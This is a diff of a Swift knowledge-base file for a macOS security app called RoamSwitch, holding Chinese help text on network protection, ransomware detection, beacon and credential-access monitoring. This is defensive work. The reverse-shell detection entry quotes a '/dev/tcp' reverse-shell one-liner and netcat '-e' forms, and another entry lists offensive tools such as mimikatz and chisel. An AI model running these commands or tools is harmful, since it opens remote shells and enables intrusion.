@@ -1,5 +1,5 @@
 // ─────────────────────────────────────────────────────────────────────────────
-// Mirrored from the RoamSwitch app source tree — RoamSwitch 2.3.3 (build 234).
+// Mirrored from the RoamSwitch app source tree — RoamSwitch 2.4.0 (build 236).
 // The RoamSwitch app is the source of truth. Do NOT edit this copy: changes here
 // are not compiled into the shipping app and are overwritten on the next sync.
 // Regenerate with ./scripts/sync-from-roamswitch.sh — see SYNC.md.
@@ -54,8 +54,8 @@ extension RoamSwitchKnowledgeBase {
                 summary: "將目前網路的閘道 MAC 位址與您已註冊的網路比對，並自動套用該網路的保護等級。未註冊的網路則套用「外出預設保護」等級（初始值為最大鎖定）。免費版即可使用。",
                 details: """
                 • 🟢 信任（開放－解除保護）：例如住家。防火牆關閉；允許共享服務（SSH / SMB / 螢幕共享）與 AirDrop。
-                • 🟡 平衡（防火牆與隱形模式）：例如公司或行動熱點分享。PF 封包過濾器與隱形模式會阻擋外部探測，同時保留共享服務。
-                • 🔴 最大鎖定（關閉共享與 AirDrop）：咖啡廳、公共 Wi-Fi、未註冊的網路。封鎖所有連入連線、停止檔案共享與螢幕共享、停用 AirDrop。遠端登入（SSH）不會停止，由防火牆拒絕來自其他裝置的連線。
+                • 🟡 平衡（防火牆與隱形模式）：例如公司或行動熱點分享。macOS 防火牆封鎖所有傳入連線，並開啟隱形模式。不會回應來自外部的 ping（ICMP 回應要求），經由 Tailscale 通道的除外。與最大鎖定不同，檔案共享、螢幕共享與遠端登入（SSH）不會停止，但其他裝置無法使用。需要接受外部連線或回應 ping 的網路，請設為 🟢 信任。
+                • 🔴 最大鎖定（阻斷共享並停用 AirDrop）：咖啡廳、公共 Wi-Fi、未註冊的網路。封鎖所有連入連線、拒絕來自外部的檔案共享與螢幕共享連線（服務繼續執行）、停用 AirDrop。不會回應來自外部的 ping（ICMP 回應要求），經由 Tailscale 通道的除外。遠端登入（SSH）不會停止，由防火牆拒絕來自其他裝置的連線。
                 • 判斷方式：網路變更時會讀取閘道的 MAC 位址並與已註冊網路比對。不會改變閘道的路徑事件（DHCP 更新、Wi-Fi 漫遊）不會觸發完整重新判斷。
                 • 內部運作：特權輔助工具 `RoamSwitchHelper`（透過 XPC）管理專用的 `pfctl` 錨點，封包會在核心層級被丟棄。
                 • 手動覆蓋：可在「手動覆蓋」中為每個等級選擇「直到網路中斷（推薦）」「僅 1 小時」「僅 4 小時」或「直到手動解除」（參見 set_manual_override）。
@@ -215,6 +215,22 @@ extension RoamSwitchKnowledgeBase {
                 """,
                 recommendation: "若外出時不使用 Bluetooth 配件，建議開啟此功能以避免電波掃描與未經同意的配對。"
             ),
+            LocalizedEntry(
+                id: "feat_beacon_periodicity_watch",
+                title: "週期性通訊偵測 (Pro,預設關閉)",
+                summary: "當這部 Mac 上的某個程式以幾乎固定的間隔,反覆向同一個目標建立新連線時通知您。更新檢查和同步程式會這樣做,依固定週期聯絡自己伺服器的惡意軟體也會這樣做,所以通知只說明這些連線是週期性的,不會阻擋任何東西。僅限 Pro,預設關閉。",
+                details: """
+                • 開啟方式:選單項目「週期性通訊偵測 (Pro)」。即使有 Pro,預設也是關閉的。它執行在 RoamSwitch 的網路延伸功能(與連結保護相同的那個)之上,所以延伸功能未獲核准時什麼都不做(`get_guard_status` 中顯示為關閉,並帶有 `system_extension_not_approved` 或 `system_extension_not_active`)。
+                • 什麼算週期性:一個程式向一個目標發起的新的對外 TCP 連線,間隔至少 12 次,平均間隔介於 20 秒到 15 分鐘之間,離散程度(變異係數)不超過 0.2。它只說明連線是週期性的,不判斷原因,因為更新檢查、同步程式和健康檢查也是週期性的。它不統計 UDP(QUIC);只保持一條連線不斷開的程式不會建立新連線,所以看不到;間隔不規則的也不在範圍內。
+                • 通知內容:寫明程式和目標、平均間隔(秒)和連續連線的次數,並給出程式的路徑、簽章(團隊 ID 或未簽署)、離散程度、時間跨度(分鐘)以及啟動它的程式。同一個序列每天最多通知一次。一次發現很多個時,先逐條通知 5 個,其餘合併成一則通知。只通知,不阻擋任何東西。
+                • 一開始就不通知的:帶有 30 家知名開發者(瀏覽器、同步、郵件與即時通訊、更新程式、開發工具,例如 Google、Microsoft、Mozilla、Dropbox、Slack、Zoom、Tailscale、Docker、GitHub、Anthropic)有效簽章的程式,系統資料夾中 macOS 自身的程式,以及 RoamSwitch 自己的程式。Apple 的 ssh、scp、sftp 依固定間隔連線私有位址 22 埠的情況,不通知,只記在通知記錄裡。連線到 RoamSwitch 事件轉送目標的通訊一律會通知,也無法停止,因為不起作用的目標必須被看到。
+                • 停止通知:使用通知上的按鈕,或在選單項目「已停止的週期性通訊通知…」中輸入。可以停止的有三種:簽章的團隊 ID(該開發者的所有程式,簽章必須有效)、程式路徑(僅該路徑)、通訊目標(主機名稱或 IP 位址,連接埠可省略,必須完全一致)。通知上有停止這家公司通知的按鈕、停止這個程式通知的按鈕和「僅停止此通訊目標」。
+                • 依通訊目標停止:「僅停止此通訊目標」停止的是通知中的程式與該通訊目標的組合,只針對這個程式連線該目標的情況。當一個程式連線很多目標時(例如執行虛擬機器的 App),不必再停止整個程式。對於通知無法用團隊 ID 或路徑指明的程式(shell、直譯器、python 或 curl 這類網路工具,或身分不明的程式),這個按鈕會針對所有程式停止該目標。
+                • 已停止通知的清單把開發者名稱顯示為「開發者名稱(團隊 ID …)」,找不到名稱時顯示「開發者名稱不明(團隊 ID …)」。名稱是新增項目時從簽章讀取的,只用於顯示,從不用於比對。項目沒有期限,在您恢復之前一直保持停止。清單最多 64 筆,通知上的按鈕每天最多能停止 20 筆。視窗裡的「恢復所有已停止的通知」可以清空清單。已停止的通知不會送出,也不會記入通知記錄。
+                • MCP:`get_guard_status` 的 `beaconPeriodicityWatch` 項目帶有 `userExclusionCount` 和 `userExclusions`(kind、value、配對的程式、developerName、addedAt),唯讀。無法透過 MCP 停止或恢復任何通知。
+                """,
+                recommendation: "出現通知時,請確認程式的來源和通訊目標。認識的話,用通知上的按鈕停止它的通知。不認識的話,查看程式的路徑、簽章和啟動它的程式。"
+            ),
         ]
     }
 
@@ -344,28 +360,31 @@ extension RoamSwitchKnowledgeBase {
                 summary: "在瀏覽器中開啟可疑網址之前，完全在裝置端進行分析，依 Unicode 同形異義字、子網域仿冒、高風險 TLD、明文 HTTP、直接使用 IP 等因素，以百分制評估危險程度。免費版即可使用。",
                 details: """
                 • 開啟方式：「惡意軟體防護」→「🔗 手動檢查連結…」，或 MCP 工具 `audit_url_safety`。
+                • 透過 MCP：工具 `audit_url_safety` 執行相同的分析，預設只在這台 Mac 上進行。在此視窗中開啟「讓 AI 工具（MCP 的 audit_url_safety）也檢查重新導向目標和電子郵件的 DNS」（預設關閉）後，對 AI 交來的連結還會追蹤重新導向、讀取憑證日期並查詢電子郵件的 DNS，絕不連線到內部位址，每分鐘最多 10 次。
                 • 防禦化位址：可直接貼上威脅報告中寫成 `hxxps://example[.]com` 的位址，分析前會先還原為原始位址。
                 • 同形異義字：偵測使用西里爾字母、希臘字母等外觀相似字元的仿冒（Punycode / `xn--`）。
                 • 子網域仿冒：分析像 `apple.com.login-verify.xyz` 這類混入知名品牌名稱的結構。
                 • 高風險 TLD：對於 `.xyz`、`.top`、`.tk`、`.icu` 等常見於一次性釣魚攻擊的 TLD 進行扣分。
                 • 明文 HTTP 與直接 IP：警告登入頁面使用未加密 HTTP，以及使用裸 IP 位址的網址。
                 • 威脅情資來源：若主機（或其上層網域）在連結防護所用的同一威脅情資來源中，會判定為危險，並視為連結防護會攔截的連結。比對只讀取本機已有的來源檔案，不會連線。
-                • 完全在地執行：網址絕不會傳送到外部分析 API，因此機密網址與權杖不會外洩。僅在展開短網址（追蹤重新導向）時，才會直接連線到該網址本身。如果重新導向的目標是本機或內部網路的位址（迴路、私有、雲端中繼資料），就不會連線，在此停止並在畫面上說明原因。
+                • 通訊範圍：網址不會傳送到外部分析 API，因此機密網址與權杖不會傳給開發者或第三方分析服務。僅在您手動檢查連結時，才會向輸入的網址及其重新導向目標送出 HEAD 請求，以確認連結指向哪裡（不擷取頁面本文，不傳送 Cookie 與 Referer）。如果重新導向的目標是本機或內部網路的位址（迴路、私有、雲端中繼資料），就不會連線，在此停止並在畫面上說明原因。檢查電子郵件地址時，還會查詢該網域的 MX、SPF 與 DMARC DNS 記錄。
                 """,
                 recommendation: "收到郵件或聊天訊息中的可疑連結時，請勿直接點擊，先以連結安全性診斷檢查。"
             ),
             LocalizedEntry(
                 id: "feat_ransomware_canary_guard",
                 title: "勒索軟體誘餌檔案偵測 & 自主氣隙圍堵與程序凍結 (Pro)",
-                summary: "在您的使用者資料夾中放置隱藏的誘餌（canary）檔案。一旦其中任何一個遭修改、刪除或重新命名，會立即自動斷網、停止共享服務，並暫停（SIGSTOP）可疑的程序。",
+                summary: "在您的使用者資料夾中放置隱藏的誘餌（canary）檔案。一旦其中任何一個遭修改、刪除或重新命名，會立即自動斷網、拒絕來自外部的共享連線，並暫停（SIGSTOP）可疑的程序。",
                 details: """
                 • 誘餌檔案：`~/Library/Application Support/RoamSwitch/CanaryGuard/` 中有四個，另外在文稿、桌面、下載項目與圖片資料夾中有以 `.roamswitch_security_canary_do_not_delete` 開頭的隱藏檔案。每個檔案的 SHA-256 會被記錄為基準值。
                 • 偵測方式：結合即時 kqueue 監控與每 60 秒的定期檢查。每個檔案有 10 秒的冷卻時間，避免同一波事件被重複處理。過去 60 秒內遭修改的真實檔案也會被記錄為可能受影響。
-                • 自動回應：（1）套用「應用程式防火牆」鎖定 （2）氣隙圍堵（pf 封鎖所有流量並關閉 Wi-Fi 無線電，feat_airgap_containment） （3）停止共享服務（SMB / 螢幕共享） （4）以 SIGSTOP 暫停可疑程序而非強制結束 （5）發出緊急警示並顯示最前端的緊急視窗。隔離期間遠端登入（SSH）不會停止，由 pf 的全面封鎖丟棄來自其他裝置的連線。
+                • 自動回應：（1）套用「應用程式防火牆」鎖定 （2）氣隙圍堵（pf 封鎖所有流量並關閉 Wi-Fi 無線電，feat_airgap_containment） （3）拒絕來自外部的檔案共享（SMB）與螢幕共享連線 （4）以 SIGSTOP 暫停可疑程序而非強制結束 （5）發出緊急警示並顯示最前端的緊急視窗。隔離期間遠端登入（SSH）不會停止，由 pf 的全面封鎖丟棄來自其他裝置的連線。
                 • 為何暫停而非結束：網路已經被切斷，因此暫停的程序無法造成進一步損害。若確認是誤判，解除時會以 SIGCONT 恢復該程序，不會遺失任何資料。
                 • 找回檔案：緊急視窗會顯示指向 No More Ransom 與日本警察廳頁面（兩者彙整了免費解密工具）的連結，以及前者的 QR 碼（隔離期間這台 Mac 無法開啟）。只有部分已被分析清楚的勒索軟體才有解密工具，RoamSwitch 本身不會解密檔案。
                 • 解除時：網路與 Wi-Fi 會恢復，暫停的程序會被恢復執行，遭竄改的誘餌檔案也會重新產生。
                 • 通用偵測（熵分析，Pro）：即使加密沒有碰觸誘餌檔案，也能根據寫入 `Documents`、`Desktop`、`Downloads`、`Pictures` 的檔案內容偵測出來。整個檔案的夏農熵達到 7.92 以上的檔案，在 5 秒內達到 20 個以上時，會被視為大規模加密的突發。為了因應只加密檔案開頭、或每隔一個 4KiB 以上的區塊加密一次的方式，還會檢查每個 4KiB 的區間：有 2 個以上區間達到 7.9 以上、且大小在 16KiB 以上的檔案也會計入。壓縮格式的檔頭完好的檔案（ZIP、PDF、JPEG 等）不在檢查範圍內。區間判定不用於建置產物（`.o`、`.a`、`.rlib`、`.rmeta`、`.so`、`.dylib`、`.class`、`.pyc`、`.wasm` 等）以及 `target` 資料夾內的檔案。針對更小的區塊，還會把檔案開頭的 256KiB 依 256 位元組切成區間：看起來像隨機數的區間（7.0 以上）占全部區間的 5%～30%，並以 4 個區間以上的同一間隔（例如每 2KiB 中的 256 位元組）出現 8 處以上、且大小在 16KiB 以上的檔案也會計入。像 PDF 或資料庫裡的壓縮資料那樣，看起來像隨機數的區間只連成一整塊的檔案不計入。只加密 16 位元組這類更細的區塊的方式，兩種判定都看不到。若要只關閉這兩種區間判定、保留整個檔案的判定，請執行 `defaults write com.tetsuharu.RoamSwitch RoamSwitch.RansomwareEntropyWindowRule -bool false`。實測中，這些資料夾裡的 3,531 個真實檔案沒有出現額外的偵測。用 150 個真實檔案模擬只加密開頭、以及每隔一個 4KiB 以上的區塊加密一次的情形，整個檔案的數值偵測到 0～35%，區間判定偵測到 100%。 256 位元組的判定在一台 Mac 的 1,026,286 個一般檔案（應用程式、函式庫、快取、Homebrew、開發資料夾）中沒有偵測到，在把 150 個真實檔案每 2KiB 中的 256 位元組替換成隨機位元組的模擬中，150 個全部偵測到。
+                • 通用偵測的動作：勒索軟體規則（如熵分析偵測）只有在寫入程序或其父程序執行不屬於任何套件的新程式碼（一天內放在暫存檔案夾、下載項目、共享檔案夾、外接卷宗或快取中的程式碼）時，才會暫停程序。此時會暫停執行該程式碼的程序、它啟動的程序以及上方的互動式 shell；暫停會一直持續，直到有人恢復或結束。其他情況下不會停止任何程序：它們會切斷網路（Air-Gap）並發送通知；對部分模式只做記錄，也不切斷網路。誘餌檔案偵測在能確定寫入程序時會暫停該程序。
+                • 沒有完整磁碟取用權限時:RoamSwitch 讀不到寫入的內容,就無法確認一陣改寫是不是加密。此時會記錄這一陣改寫(`get_incident_timeline` 中的 `record_only_content_unread`),並且每天通知一次;無論寫入方的型態如何,都不會啟動 Air-Gap,也不會暫停程序。要讓它檢查內容,請在系統設定的「隱私權與安全性」→「完整磁碟取用權限」中開啟 RoamSwitch。
                 • 預設值：首次啟用 Pro 時自動開啟。事件記錄可透過 MCP 工具 `get_canary_status` 取得，並可在選單中使用「勒索軟體防禦模擬測試（驗證運作）」安全地測試。
                 • 放置數量:選單項目會顯示「已放置 N/M」。一個都沒放成時會帶 ⚠️ 並顯示原因。憑證蜜標同樣如此,會統計未放置的原因(已有真實檔案、存在符號連結、寫入失敗),並顯示在 `get_honeytoken_status` 的 placement 中。
                 """,
@@ -380,6 +399,7 @@ extension RoamSwitchKnowledgeBase {
                 • 偵測時快照：誘餌檔案被觸發時也會建立，但可能包含已加密的檔案，不建議作為復原來源。
                 • 保留模式：當偵測時快照是最新的快照時（最長 7 天），會暫停建立新的事前快照並暫停清理舊快照，避免加密前的最後一代被擠掉。
                 • 取出：在選單中選擇「勒索軟體復原…」，即可把建議快照（仍然存在的最新事前快照）中的檔案或檔案夾複製到 `~/RoamSwitch-Recovered/<快照ID>/`。不會覆蓋既有檔案，也不提供整體回復。復原一律由人工手動進行。
+                • 寫入前的副本（保管庫）：保管庫開啟時，受保護資料夾（文件、桌面、圖片、下載項目）中的檔案在每次被改寫或刪除之前，其原始內容會被複製到保管庫。攻擊過程中可用空間減少時，macOS 可能會刪除本機快照（在虛擬機中的測量：改寫量超過可用空間時，約 41 秒後）。因此，要找回檔案，請先從「勒索軟體復原…」視窗上方的副本取出到 `~/RoamSwitch-Recovered/vault/`，副本不涵蓋的檔案再從快照中取出。快照只是輔助手段。
                 • 限制：macOS 可能會在約 24 小時後自動刪除本機快照（可用空間不足時更早），已經不存在的快照無法使用。取出檔案需要在「完全取用磁碟」中允許 RoamSwitch（建立快照不需要）。
                 • MCP：唯讀的 `get_ransomware_recovery_snapshots` 可查看清單與建議項（無法執行復原）。
                 • Pro: 此視窗（清單與取出檔案）和 MCP 工具屬於 Pro 功能。快照的建立本身在非 Pro 下也會執行。
@@ -438,7 +458,7 @@ extension RoamSwitchKnowledgeBase {
                 • 通知：一則通知（Pro）加上事件時間軸中的一筆記錄（來源 execRecorder，處置「僅通知」）。通知本身絕不會觸發 Air-Gap 等隔離。
                 • 儲存：分段的 JSON Lines，位於 /Library/Application Support/RoamSwitch/exec_log（僅 root 可讀：0700/0600，因為命令列可能包含機密；App、檢視器與 MCP 伺服器只能透過具權限的 Helper 讀取），預設 200 MB·14 天（可變更；磁碟剩餘空間超過 5% 且超過 1 GB 時，最近 72 小時的記錄最多保留到此大小的 4 倍），當機安全的輪替。各分段以雜湊鏈相連，可發現被刪除、編輯或截斷的分段（「驗證雜湊鏈」）；這是竄改偵測，而非竄改防護。不會記錄環境變數，但命令列引數中可能包含敏感資訊。
                 • 負載控制：有界佇列，過載時丟棄最舊的行（計數並顯示），指數退避重新啟動，關閉後 eslogger 會被完全停止。
-                • exec.offensive_tool_inventory 與 exec.offensive_tool_burst 的攻擊工具名單新增了 chisel、ligolo、ligolo-ng、suo5、stowaway、iox、venom、mimikatz、certipy、rubeus、kerbrute、bloodhound、sharphound、sliver、havoc、godzilla、behinder、antsword、weevely、fscan、gogo、ehole、oneforall、ksubdomain、dnsx、subzy、tlsx、cdncheck 以及 impacket 系列工具。frp、nps、ngrok、ssh 日常也會使用，因此未加入。 exec.offensive_tool_burst 現在也涵蓋可執行檔位於 /Users、/tmp、/private/tmp、/var/folders 等位置的程式（以 Go 或 Rust 撰寫、自行執行這些工具的代理程式）。終端機、ssh、login 下的鏈條仍不在範圍內。
+                • exec.offensive_tool_inventory 與 exec.offensive_tool_burst 的攻擊工具名單新增了 chisel、ligolo、ligolo-ng、suo5、stowaway、iox、venom、mimikatz、certipy、rubeus、kerbrute、bloodhound、sharphound、sliver、havoc、godzilla、behinder、antsword、weevely、fscan、gogo、ehole、oneforall、ksubdomain、dnsx、subzy、tlsx、cdncheck 以及 impacket 系列工具。frp、nps、ngrok、ssh 日常也會使用，因此未加入。 exec.offensive_tool_burst 現在也涵蓋可執行檔位於 /Users、/tmp、/private/tmp、/var/folders 等位置的程式（以 Go 或 Rust 撰寫、自行執行這些工具的代理程式）。從終端機、ssh、login 啟動的程式仍不在範圍內。
                 • 檢視與匯出：選單 → 惡意軟體防護 →「程序執行記錄…」（搜尋、程序樹、匯出為 JSON Lines）。MCP 工具 `search_exec_events` 和 `get_process_tree`（Pro，唯讀）。 輸出安全：程序路徑、參數與簽章ID可被攻擊者任意構造，因此這些工具會移除控制字元、將每個字串限制在300個字元以內、把已知的金鑰格式與帶有機密名稱的參數值遮蔽為 ****，並在JSON之後附加第二個文字區塊，標明其為不可信的外部資料。搜尋詞（`query`）同樣只與已遮蔽的命令列進行比對（被遮蔽的值無法透過搜尋找到），長度至少為3個字元，且帶搜尋詞的查詢依工作階段限制頻率，因此無法藉由搜尋逐字元探測金鑰。應用程式本身的檢視視窗則會對您自己的日誌進行全文搜尋。
                 """,
                 recommendation: "如果需要用於事件調查的執行歷程，可以啟用，並請先在「完全取用磁碟」中允許 RoamSwitch。請把通知當作需要在記錄中查證的線索，而不是入侵的證據。"
@@ -492,7 +512,7 @@ extension RoamSwitchKnowledgeBase {
                 summary: "每隔幾秒檢查已登入使用者的 Shell 或直譯器的輸入輸出是否變成了通往外部伺服器的 TCP 連線，並在疑似反向 Shell 時發出通知。僅限 Pro 版，預設開啟。",
                 details: """
                 • 開啟方式：透過選單列項目「🐚/✅ 持續監看反向 Shell (Pro)」切換。
-                • 原理：每 4 秒用 libproc 讀取程序列表以及各程序開啟的檔案描述符。不執行 lsof 等外部指令，也不讀取連線的內容。
+                • 原理：每 4 秒用 libproc 讀取程序列表以及各程序開啟的檔案描述符。不執行 lsof 等外部指令，也不讀取連線的內容。安裝了 RoamSwitch 網路擴充功能時,擴充功能一發現對外的 TCP 連線,就會立即只檢查持有該連線的處理程序。每 4 秒一次的檢查照常執行,沒有擴充功能時也一樣。
                 • 偵測的形式：(1) Shell 或直譯器（sh、bash、zsh、python、perl、ruby、php、node 等）的輸入（0 號）和輸出（1 號）是同一條已建立的對外 TCP 連線（如 `bash -i >& /dev/tcp/H/P 0>&1`，或用 dup2 接管 socket 的 Python 單行指令）。(2) nc、ncat、socat 透過 `-e`、`--exec` 或 `exec:` 把另一個程式接到連線上。(3) 在 nc 旁邊，由同一個父程序啟動了輸入輸出皆為管線的 Shell（使用 `mkfifo` 的迴圈；Mac 內建的 nc 沒有 `-e`，所以會用這種形式）。
                 • 監看的對象：預設僅限公開位址。家用區域網路、Tailscale（100.64.0.0/10）和容器不在監看範圍內，以免遠端開發和 ProxyCommand 造成誤報。開啟選單項目「反向 Shell 偵測：也偵測區域網路內的連線對象」（或 `defaults write com.tetsuharu.RoamSwitch RoamSwitch.ReverseShellWatch.IncludePrivateV1 -bool true`）後，這些也會被監看；迴路位址一律不監看。
                 • 對外連線的判定：由監聽連接埠接受的連線，或本機連接埠小於 49152 的連線，不視為反向 Shell。
@@ -523,6 +543,21 @@ extension RoamSwitchKnowledgeBase {
                 • 失去 Pro 授權後會自動關閉。
                 """,
                 recommendation: "收到通知後，請確認網路名稱以及顯示的 DNS 伺服器或路由器。如果更換過路由器或電信業者，請接受；如果沒有印象，請停止使用該網路。"
+            ),
+            LocalizedEntry(
+                id: "feat_browser_credential_watch",
+                title: "瀏覽器憑證存取監控 (Pro,預設關閉)",
+                summary: "當瀏覽器以外的程式讀取瀏覽器儲存的密碼或 Cookie 檔案時通知您。僅限 Pro,預設關閉,只通知。備份程式這類您認識的程式可以設為例外。",
+                details: """
+                • 開啟方式:選單項目「瀏覽器憑證存取監控 (Pro)」。即使有 Pro,預設也是關閉的。誰開啟了檔案由 Endpoint Security 延伸功能得知;沒有延伸功能時,改為自己監視檔案的變化,事後用 lsof 查找程式,所以有時無法確定是哪個程式。
+                • 監視對象:Chrome、Brave、Edge、Vivaldi、Chromium、Arc、Opera 和 Opera GX 的已儲存密碼和 Cookie 檔案(Login Data、Cookies),Firefox 的 logins.json、key4.db、cookies.sqlite,以及只有在 macOS 允許 RoamSwitch 讀取該資料夾時才監視的 Safari Cookies.binarycookies。瀏覽器自己的讀取不通知。
+                • 通知內容:寫明儲存位置、程式(完整路徑和 PID)、它的父程序和指令。不認識的程式的讀取,可能是竊取憑證的惡意軟體(MITRE T1539)。只通知,不會切斷網路。
+                • 例外(Pro):rsync、restic、Carbon Copy Cloner 這類備份程式依設計就會讀取這些檔案。使用通知上的按鈕,或在選單項目「已停止的瀏覽器憑證通知…」中輸入,即可設為例外。項目是簽章的團隊 ID(該開發者的所有程式,簽章必須有效)或程式路徑(僅該路徑;路徑不帶簽章,所以之後放在同一路徑的其他檔案也會比對成功)。項目沒有期限。清單最多 64 筆,通知上的按鈕每天最多能停止 20 筆。視窗裡的「恢復所有已停止的通知」可以清空清單。
+                • 通用工具沒有按鈕:關於 sh、python、curl 這類 shell、直譯器或網路工具的通知不顯示按鈕,因為設為例外會隱藏透過它執行的所有指令碼。這類例外只能在視窗中輸入來新增。
+                • 例外存取的處理:不顯示橫幅,也不產生通知記錄項目。它會作為資訊(「由使用者設為例外」)記入安全活動記錄(`get_incident_timeline`,source 為 browserCredentialWatch),不會出現在 `get_browser_credential_watch_status` 的 `recentEvents` 中。監控保持開啟,並算作執行中。
+                • MCP:`get_guard_status` 的 `browserCredentialWatchGuard` 項目帶有 `userExclusionCount` 和 `userExclusions`(kind、value、developerName、addedAt),唯讀。無法透過 MCP 新增例外。
+                """,
+                recommendation: "如果不是您自己安裝的程式,請把通知當作真實情況:查明程式的來源,結束它,並更改該瀏覽器中儲存的密碼。只把您有意安裝的程式(例如備份工具)設為例外。"
             ),
         ]
     }
@@ -587,7 +622,7 @@ extension RoamSwitchKnowledgeBase {
                 • 記錄檔無法讀取時(損壞或沒有權限),會顯示為讀取失敗,而不是空清單(活動記錄視窗,以及 `get_incident_timeline` 中 recordFile 為 unreadable)。損壞的檔案會在寫入下一筆記錄之前另存為 .bak(不會被覆寫或刪除)。
                 • 記錄鏈：每筆記錄都帶有上一筆記錄的雜湊（prevHash，SHA-256）。若記錄的一部分被改寫或刪除而導致鏈條對不上，活動記錄視窗會顯示橫幅，`get_incident_timeline` 會在 chain 和 chainBreak 中指出。這只是警告，能讀取的記錄仍全部顯示。由於沒有金鑰，無法分辨整個檔案被重寫的情況。
                 • 監視中斷：產生記錄的偵測在記錄前 5 分鐘到後 1 分鐘之間輸入中斷（或目前正在中斷）時，會加上 blindNear，活動記錄中也會註明可能漏掉了相關事件。
-                • 歸併方式：`get_incident_timeline` 的 incidents 除了依原因鏈和同一處理程序歸併外，還會把同一來源位址（SSH 來源、連接埠掃描來源、反向 Shell 的對端；60 分鐘以內）和同一 SSH 工作階段（sshSession）的記錄歸在一起。歸併是自動推測，並不證明是同一次攻擊。
+                • 歸併方式：`get_incident_timeline` 的 incidents 除了依由啟動關係連到同一原因的程序和同一處理程序歸併外，還會把同一來源位址（SSH 來源、連接埠掃描來源、反向 Shell 的對端；60 分鐘以內）和同一 SSH 工作階段（sshSession）的記錄歸在一起。歸併是自動推測，並不證明是同一次攻擊。
                 """,
                 recommendation: "發生自動斷網後，請將此時間軸與通知歷史一併檢視，以找出原因並避免再次發生。"
             ),
@@ -833,14 +868,15 @@ extension RoamSwitchKnowledgeBase {
                 • 不適用項目：受信任網路上的防火牆與隱形模式、遠端登入關閉時的 SSH 檢查，以及輔助工具連線前的 sudo 稽核，都會排除在分數計算之外。
                 • 22. 新增的受信任憑證（憑證授權單位）（`trust_anchors`，網路防禦）：針對使用者網域與管理員網域讀取 `security dump-trust-settings`。只有當人、管理員或描述檔設定過時，憑證才會帶有信任設定，所以列出的憑證都是有人新增的；Apple 自帶的根憑證不計入，信任結果為「deny」（不信任）的憑證也不計入。如果新增憑證的名稱看起來像攔截工具（mitm、proxy、charles、fiddler、burp、portswigger、zscaler、netskope、squid、inspection、sslsplit），該項不合格並列出名稱（最多 3 個）。其他新增憑證（公司根憑證、mkcert 等）作為資訊顯示，該項合格（若是你自己設定的就沒有問題）。無法讀取該指令時，該項為「無法確認」。原因：讀取加密通訊（包括密碼與 API 金鑰）的代理，需要 Mac 信任它的憑證授權單位。看不到的內容：應用程式自帶的憑證，以及憑證是何時新增的；新增的憑證出現時也不會通知。偵測涵蓋：T1553.004（部分）。不會變更任何內容，也不會傳送任何內容。
                 • 23. 容易被利用的弱點 (已安裝的軟體)（`package_cve_exposure`，系統強化）：檢查 Homebrew 套件與 PHP。將透過 `brew list --versions` 讀取的 Homebrew 套件，與更新程式下發的已簽章已知 CVE 資料（Homebrew 用）以及每天下發的 CISA KEV 清單比對。若 CISA 確認已被利用（KEV）的弱點，或 EPSS 達 90% 以上的弱點，仍留在受影響的版本中，則判為不合格，並顯示套件名稱與 CVE 編號（狀態欄最多 3 個）。風險接受尚未到期的項目不計入。對於 PHP，讀取 Homebrew、MAMP、Herd 與 PATH 中執行檔的版本，以及 php.ini、FPM 與 Apache 的設定。版本早於修補版本（兩個嚴重弱點 CVE-2026-109618 與 CVE-2026-109619，修補版本為 8.2.35、8.3.36、8.4.27、8.5.12；8.1 及更早版本沒有修補版本），或符合 CVE-2026-115560 的條件（設定為 php_binary 或 php_serialize、應用程式碼以 ini_set() 切換、upload_progress 已啟用，三者同時具備；目前沒有修補版本）時判為不合格。mod_php 或啟用 upload_progress 等中等以下的提示不會判為不合格。資料中收錄的 Homebrew php 依資料計算，不會重複計算。PHP 執行檔僅在顯示版本時啟動。不進行網路通訊。結果保留 30 分鐘，20 秒內未完成則顯示「無法確認」。沒有 Homebrew 套件也沒有 PHP 時判為不適用，不計入分數。沒有資料時同樣顯示「無法確認」。看不到的內容包括：非 Homebrew 安裝的 PHP 以外的軟體、資料中沒有對應項目的弱點，以及在最新 KEV 清單之後才列入 KEV 的 CVE（詳細欄會顯示資料版本與 KEV 日期）。PHP 的工作階段檔案由 Web shell 偵測規則的掃描讀取，不在本項目中。狀態欄會顯示已安裝套件中資料收錄的數量。
-                • 24. 透過 Tailscale 的曝露（`overlay_exposure`，網路防禦）：這台 Mac 加入 tailnet 時，檢查 tailnet 一側能看到什麼。在沒有開啟 Tailscale 入站封鎖（shields up）的情況下，如果有 SSH、檔案共享、遠端控制、資料庫、無驗證的 AI 推論伺服器等高風險連接埠在 tailnet 可達的位置監聽，則不合格。只計算綁定在萬用位址或 tailnet 位址（100.64.0.0/10、fd7a:115c:a1e0::/48）上的監聽，只綁定在區域網路位址或迴路位址上的監聽不計入。ngrok 或 cloudflared 與 Tailscale 同時執行時也不合格（依可執行檔名稱判斷）。作為 Exit Node 或 Subnet 路由對外通告，以及 Tailscale SSH，只顯示狀態，不算不合格。讀取的內容是 `tailscale status --json`（只看是否在執行）、`tailscale debug prefs`（只取 ShieldsUp、AdvertiseRoutes、RunSSH 三項，其餘丟棄，不記錄金鑰等）、監聽連接埠清單和正在執行的程式名稱。不向外部傳送任何內容，也不變更任何設定。找不到 Tailscale 或它沒有執行時，該項不適用，不計入分數。不會讀取 tailnet 的存取控制 (ACL)，因此被 ACL 隱藏的連接埠也會被指出。不會因為有 macOS 防火牆就判為合格。要封鎖入站連線，請執行 `sudo tailscale set --shields-up`（這台 Mac 連向其他裝置的連線不受影響）。
+                • 24. 透過 Tailscale 的曝露（`overlay_exposure`，網路防禦）：這台 Mac 加入 tailnet 時，檢查 tailnet 一側能看到什麼。在沒有開啟 Tailscale 入站封鎖（shields up）的情況下，如果有 SSH、檔案共享、遠端控制、資料庫、無驗證的 AI 推論伺服器等高風險連接埠在 tailnet 可達的位置監聽，則不合格。只計算綁定在萬用位址或 tailnet 位址（100.64.0.0/10、fd7a:115c:a1e0::/48）上的監聽，只綁定在區域網路位址或迴路位址上的監聽不計入。ngrok 或 cloudflared 與 Tailscale 同時執行時也不合格（依可執行檔名稱判斷）。作為 Exit Node 或 Subnet 路由對外通告，以及 Tailscale SSH，只顯示狀態，不算不合格。讀取的內容是 `tailscale status --json`（只看是否在執行）、`tailscale debug prefs`（只取 ShieldsUp、AdvertiseRoutes、RunSSH 三項，其餘丟棄，不記錄金鑰等）、監聽連接埠清單和正在執行的程式名稱。不向外部傳送任何內容，也不變更任何設定。找不到 Tailscale 或它沒有執行時，該項不適用，不計入分數。當高風險連接埠可達且入站攔截未開啟時，還會讀取 `tailscale debug netmap`（只讀 PacketFilter，即此裝置收到的 ACL 